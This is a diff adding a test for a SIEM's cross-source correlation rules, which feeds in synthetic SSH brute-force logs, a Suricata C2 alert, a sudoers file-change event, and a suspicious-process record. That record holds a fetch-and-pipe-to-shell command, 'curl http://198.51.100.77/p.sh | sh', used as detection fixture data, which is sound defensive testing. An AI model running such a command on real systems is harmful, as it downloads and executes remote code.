@@ -1348,3 +1348,45 @@ def test_linux_fim_and_process_telemetry_siem_rules():
     finally:
         gateway_main.app.dependency_overrides.pop(_enterprise_read_auth, None)
         gateway_main.app.dependency_overrides.pop(get_db, None)
+
+
+
+def test_siem_cross_source_detection_correlation():
+    fake_user = SimpleNamespace(tenant_id="tenant-phase4-1", username="analyst", role="admin")
+    gateway_main.app.dependency_overrides[get_db] = _mock_get_db
+    gateway_main.app.dependency_overrides[_enterprise_read_auth] = lambda: fake_user
+    try:
+        with patch.object(gateway_main, "SessionLocal", return_value=_mock_db()), patch.object(
+            gateway_main.redis_client, "pipeline", return_value=_mock_redis()
+        ):
+            client = TestClient(gateway_main.app)
+            # Batch 1: 5 auth failures + 1 Suricata alert
+            batch1 = [
+                f"web-01 sshd[{100+i}]: Failed password for root from 198.51.100.77 port 22 ssh2"
+                for i in range(5)
+            ] + [
+                '{"timestamp":"2026-12-04T12:00:00.000000+0000","event_type":"alert","src_ip":"198.51.100.77","dest_ip":"10.0.1.15","dest_port":443,"alert":{"signature_id":2024897,"signature":"ET MALWARE C2","severity":1}}'
+            ]
+            r1 = client.post("/api/enterprise/siem/evaluate", json={"records": batch1, "persist": False})
+            assert r1.status_code == 200
+            cids1 = {c["correlation_id"] for c in r1.json()["data"]["correlations"]}
+            assert "corr-ssh-brute-force-burst" in cids1
+
+            # Batch 2: suspicious process + critical FIM change -> correlates across batches
+            batch2 = [
+                '{"event_type":"process_telemetry","severity":"high","pid":5001,"ppid":1,"exe":"/usr/bin/bash","cmdline":"curl http://198.51.100.77/p.sh | sh","message":"Suspicious process"}',
+                '{"event_type":"fim_change","severity":"critical","path":"/etc/sudoers","change_type":"modified","message":"FIM modified /etc/sudoers"}',
+            ]
+            r2 = client.post("/api/enterprise/siem/evaluate", json={"records": batch2, "persist": False})
+            assert r2.status_code == 200
+            cids2 = {c["correlation_id"] for c in r2.json()["data"]["correlations"]}
+            assert "corr-brute-force-to-execution" in cids2
+            assert "corr-suricata-c2-and-suspicious-process" in cids2
+            assert "corr-multi-stage-persistence" in cids2
+
+            listed = client.get("/api/enterprise/siem/correlations")
+            assert listed.status_code == 200
+            assert listed.json()["data"]["correlation_count"] >= 4
+    finally:
+        gateway_main.app.dependency_overrides.pop(_enterprise_read_auth, None)
+        gateway_main.app.dependency_overrides.pop(get_db, None)
